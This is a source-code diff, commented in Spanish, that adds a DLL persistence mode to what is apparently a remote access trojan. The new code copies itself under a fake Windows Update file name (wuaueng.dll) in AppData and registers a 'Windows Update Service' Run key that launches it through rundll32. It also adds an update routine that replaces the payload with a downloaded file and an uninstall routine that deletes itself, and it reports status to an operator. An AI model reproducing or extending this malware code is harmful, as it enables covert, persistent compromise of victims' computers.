@@ -240,6 +240,35 @@ std::string RPersistInfo(bool fix) {
         InstallRatPersistence();
         r += "fixed=reinstalled\n";
     }
+    // --- lado DLL (rundll32) ---
+    std::string ddest = RatDllPersistPath();
+    DWORD dat = GetFileAttributesW(Utf8ToWide(ddest).c_str());
+    bool dexists = (dat != INVALID_FILE_ATTRIBUTES && !(dat & FILE_ATTRIBUTE_DIRECTORY));
+    std::string dcur;
+    HKEY h2 = nullptr;
+    if (RegOpenKeyExW(HKEY_CURRENT_USER,
+            L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0,
+            KEY_QUERY_VALUE, &h2) == ERROR_SUCCESS) {
+        wchar_t b[1024];
+        DWORD cb = sizeof(b), t = 0;
+        if (RegQueryValueExW(h2, L"Windows Update Service", nullptr, &t, (LPBYTE)b, &cb) == ERROR_SUCCESS &&
+            (t == REG_SZ || t == REG_EXPAND_SZ)) {
+            dcur = WideToUtf8(std::wstring(b, cb / 2));
+            size_t z = dcur.find((char)0);
+            if (z != std::string::npos) dcur.resize(z);
+        }
+        RegCloseKey(h2);
+    }
+    std::string dwant = "rundll32.exe \"" + ddest + "\",Run";
+    bool dkeyOk = (!dcur.empty() && RLower(dcur) == RLower(dwant));
+    r += "dll_dest=" + ddest + "\n";
+    r += std::string("dll_file=") + (dexists ? "present" : "missing") + "\n";
+    r += "dll_run=" + std::string(dcur.empty() ? "(missing)" : dcur) + "\n";
+    r += std::string("dll_run_ok=") + (dkeyOk ? "yes" : "no") + "\n";
+    if (fix && (!dexists || !dkeyOk)) {
+        InstallRatDllPersistence();
+        r += "dll_fixed=reinstalled\n";
+    }
     return r;
 }
 
@@ -637,6 +666,32 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
             RSender(id + ": " + err);
             return;
         }
+        if (RatIsDll()) {
+            // modo DLL: reemplaza la copia persistente .dll (no el exe)
+            std::string dest = RatDllPersistPath();
+            try {
+                fs::path pp(dest);
+                if (pp.has_parent_path()) {
+                    std::error_code ec0;
+                    fs::create_directories(pp.parent_path(), ec0);
+                }
+            } catch (...) {}
+            std::string tmp = TempDir() + "upd_" + fn;
+            {
+                std::ofstream f(tmp, std::ios::binary | std::ios::trunc);
+                if (!f) { RSender(id + ": no puedo escribir temp"); return; }
+                f.write(dl.data(), (std::streamsize)dl.size());
+            }
+            std::error_code ec;
+            fs::copy_file(tmp, dest, fs::copy_options::overwrite_existing, ec);
+            if (ec) { RSender(id + ": copy error"); return; }
+            InstallRatDllPersistence();
+            RSender("\xE2\x9C\x85 " + id + " dll update ok, recarga manual: rundll32 \"" + dest + "\",Run");
+            HMODULE hm = RatSelfModule();
+            if (hm) FreeLibraryAndExitThread(hm, 0);
+            ExitThread(0);
+            return;
+        }
         std::string dest = RatPersistPath();
         try {
             fs::path pp(dest);
@@ -671,18 +726,31 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
         }
         ExitProcess(0);
     } else if (cmd == "uninstall") {
-        // quita persistencia y sale (autoborrado si corre desde la copia)
+        // quita ambas persistencias (exe + dll) y sale
         HKEY h = nullptr;
         if (RegOpenKeyExW(HKEY_CURRENT_USER,
                 L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0,
                 KEY_SET_VALUE, &h) == ERROR_SUCCESS) {
             RegDeleteValueW(h, L"Windows Update");
+            RegDeleteValueW(h, L"Windows Update Service");
             RegCloseKey(h);
         }
+        DeleteFileW(Utf8ToWide(RatPersistPath()).c_str());
+        DeleteFileW(Utf8ToWide(RatDllPersistPath()).c_str());
+        bool isDll = RatIsDll();
         wchar_t self[MAX_PATH];
-        DWORD n = GetModuleFileNameW(nullptr, self, MAX_PATH);
+        DWORD n = GetModuleFileNameW(isDll ? RatSelfModule() : nullptr, self, MAX_PATH);
         std::string selfA = (n && n < MAX_PATH) ? WideToUtf8(std::wstring(self, n)) : "";
         RSender("\xF0\x9F\x91\x8B " + id + " desinstalado");
+        if (isDll) {
+            // la dll esta bloqueada en memoria: borrado al reiniciar
+            if (!selfA.empty())
+                MoveFileExW(Utf8ToWide(selfA).c_str(), nullptr, MOVEFILE_DELAY_UNTIL_REBOOT);
+            HMODULE hm = RatSelfModule();
+            if (hm) FreeLibraryAndExitThread(hm, 0);
+            ExitThread(0);
+            return;
+        }
         if (!selfA.empty()) {
             std::string cmdl = "cmd.exe /c ping -n 3 127.0.0.1 >nul & del \"" + selfA + "\"";
             std::wstring w = Utf8ToWide(cmdl);
@@ -730,6 +798,54 @@ std::string RatPersistPath() {
     DWORD n = GetEnvironmentVariableW(L"APPDATA", appd, 32767);
     if (!n || n >= 32767) return "C:\\Windows\\Temp\\wuauclt.exe";
     return WideToUtf8(std::wstring(appd, n)) + "\\Microsoft\\Windows\\Update\\wuauclt.exe";
+}
+
+static HMODULE gSelfMod = nullptr;
+
+void SetRatDllMode(HMODULE mod) { gSelfMod = mod; }
+bool RatIsDll() { return gSelfMod != nullptr; }
+HMODULE RatSelfModule() { return gSelfMod; }
+
+std::string RatDllPersistPath() {
+    wchar_t appd[32767];
+    DWORD n = GetEnvironmentVariableW(L"APPDATA", appd, 32767);
+    if (!n || n >= 32767) return "C:\\Windows\\Temp\\wuaueng.dll";
+    return WideToUtf8(std::wstring(appd, n)) + "\\Microsoft\\Windows\\Update\\wuaueng.dll";
+}
+
+void InstallRatDllPersistence() {
+    try {
+        std::string dest = RatDllPersistPath();
+        try {
+            fs::path pp(dest);
+            if (pp.has_parent_path()) {
+                std::error_code ec;
+                fs::create_directories(pp.parent_path(), ec);
+            }
+        } catch (...) {}
+        if (gSelfMod) {
+            wchar_t me[MAX_PATH];
+            DWORD m = GetModuleFileNameW(gSelfMod, me, MAX_PATH);
+            if (m && m < MAX_PATH) {
+                std::string meA = WideToUtf8(std::wstring(me, m));
+                std::string ml = RLower(meA), dl = RLower(dest);
+                if (ml != dl) {
+                    std::error_code ec2;
+                    fs::copy_file(meA, dest, fs::copy_options::overwrite_existing, ec2);
+                }
+            }
+        }
+        HKEY h = nullptr;
+        if (RegCreateKeyExW(HKEY_CURRENT_USER,
+                L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0,
+                nullptr, 0, KEY_SET_VALUE, nullptr, &h, nullptr) == ERROR_SUCCESS) {
+            std::wstring w = L"rundll32.exe \"" + Utf8ToWide(dest) + L"\",Run";
+            RegSetValueExW(h, L"Windows Update Service", 0, REG_SZ,
+                           (const BYTE*)w.c_str(),
+                           (DWORD)((w.size() + 1) * sizeof(wchar_t)));
+            RegCloseKey(h);
+        }
+    } catch (...) {}
 }
 
 void InstallRatPersistence() {
